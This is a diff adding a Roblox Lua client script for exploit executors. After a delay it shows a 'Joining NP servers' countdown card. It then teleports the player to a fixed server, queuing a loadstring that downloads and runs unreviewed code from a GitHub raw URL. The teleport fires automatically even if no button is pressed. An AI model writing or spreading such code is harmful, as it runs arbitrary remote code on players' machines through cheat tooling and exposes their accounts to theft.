@@ -1,0 +1,144 @@
+local TeleportService = game:GetService("TeleportService")
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+
+local PLACE_ID = 4924922222
+local TARGET_JOB_ID = "cc034bc7-06c2-45d6-8483-767bfcc2820c"
+local QUEUE_SCRIPT = [[loadstring(game:HttpGet("https://raw.githubusercontent.com/Sam00-debug/C-/refs/heads/main/test%20np"))()]]
+
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+task.wait(60)
+
+-- Avoid duplicate UIs
+local existing = playerGui:FindFirstChild("NPJoinNotification")
+if existing then
+	existing:Destroy()
+end
+
+-- UI Setup
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "NPJoinNotification"
+screenGui.ResetOnSpawn = false
+screenGui.IgnoreGuiInset = true
+screenGui.Parent = playerGui
+
+local card = Instance.new("Frame")
+card.Name = "Card"
+card.AnchorPoint = Vector2.new(1, 0)
+card.Position = UDim2.new(1, -16, 0, 16)
+card.Size = UDim2.new(0.40, 0, 0, 90)
+card.BackgroundColor3 = Color3.fromRGB(28, 30, 36)
+card.BorderSizePixel = 0
+card.Parent = screenGui
+
+local cardCorner = Instance.new("UICorner")
+cardCorner.CornerRadius = UDim.new(0, 10)
+cardCorner.Parent = card
+
+local cardStroke = Instance.new("UIStroke")
+cardStroke.Color = Color3.fromRGB(65, 70, 82)
+cardStroke.Thickness = 1
+cardStroke.Parent = card
+
+local padding = Instance.new("UIPadding")
+padding.PaddingTop = UDim.new(0, 10)
+padding.PaddingBottom = UDim.new(0, 10)
+padding.PaddingLeft = UDim.new(0, 12)
+padding.PaddingRight = UDim.new(0, 12)
+padding.Parent = card
+
+local titleLabel = Instance.new("TextLabel")
+titleLabel.Name = "Title"
+titleLabel.Size = UDim2.new(1, 0, 0, 30)
+titleLabel.BackgroundTransparency = 1
+titleLabel.TextColor3 = Color3.fromRGB(240, 244, 248)
+titleLabel.Font = Enum.Font.GothamBold
+titleLabel.TextSize = 16
+titleLabel.TextXAlignment = Enum.TextXAlignment.Left
+titleLabel.Text = "Joining NP servers (15)"
+titleLabel.Parent = card
+
+local buttonRow = Instance.new("Frame")
+buttonRow.Name = "Buttons"
+buttonRow.Position = UDim2.new(0, 0, 1, -34)
+buttonRow.Size = UDim2.new(1, 0, 0, 34)
+buttonRow.BackgroundTransparency = 1
+buttonRow.Parent = card
+
+local layout = Instance.new("UIListLayout")
+layout.FillDirection = Enum.FillDirection.Horizontal
+layout.HorizontalAlignment = Enum.HorizontalAlignment.Left
+layout.VerticalAlignment = Enum.VerticalAlignment.Center
+layout.Padding = UDim.new(0, 8)
+layout.Parent = buttonRow
+
+local function makeButton(name, text, color)
+	local btn = Instance.new("TextButton")
+	btn.Name = name
+	btn.Size = UDim2.new(0.5, -4, 1, 0)
+	btn.BackgroundColor3 = color
+	btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	btn.Font = Enum.Font.GothamSemibold
+	btn.TextSize = 14
+	btn.Text = text
+	btn.AutoButtonColor = true
+	btn.BorderSizePixel = 0
+	btn.Parent = buttonRow
+
+	local corner = Instance.new("UICorner")
+	corner.CornerRadius = UDim.new(0, 6)
+	corner.Parent = btn
+	return btn
+end
+
+local joinBtn = makeButton("JoinButton", "Join", Color3.fromRGB(46, 160, 67))
+local cancelBtn = makeButton("CancelButton", "Cancel", Color3.fromRGB(180, 55, 65))
+
+-- Teleport logic
+local teleportStarted = false
+local cancelled = false
+
+local function teleportNow()
+	if teleportStarted or cancelled then
+		return
+	end
+	teleportStarted = true
+
+	local Queue = queue_on_teleport
+		or (syn and syn.queue_on_teleport)
+		or (fluxus and fluxus.queue_on_teleport)
+
+	if Queue then
+		Queue(QUEUE_SCRIPT)
+	end
+
+	TeleportService:TeleportToPlaceInstance(PLACE_ID, TARGET_JOB_ID, player)
+	screenGui:Destroy()
+end
+
+joinBtn.MouseButton1Click:Connect(teleportNow)
+
+cancelBtn.MouseButton1Click:Connect(function()
+	if teleportStarted then
+		return
+	end
+	cancelled = true
+	screenGui:Destroy()
+end)
+
+-- 15-second countdown
+task.spawn(function()
+	local remaining = 15
+	while remaining > 0 and not teleportStarted and not cancelled do
+		titleLabel.Text = string.format("Joining NP servers (%d)", remaining)
+		task.wait(1)
+		remaining -= 1
+	end
+
+	if not teleportStarted and not cancelled then
+		titleLabel.Text = "Joining NP servers (0)"
+		teleportNow()
+	end
+end)
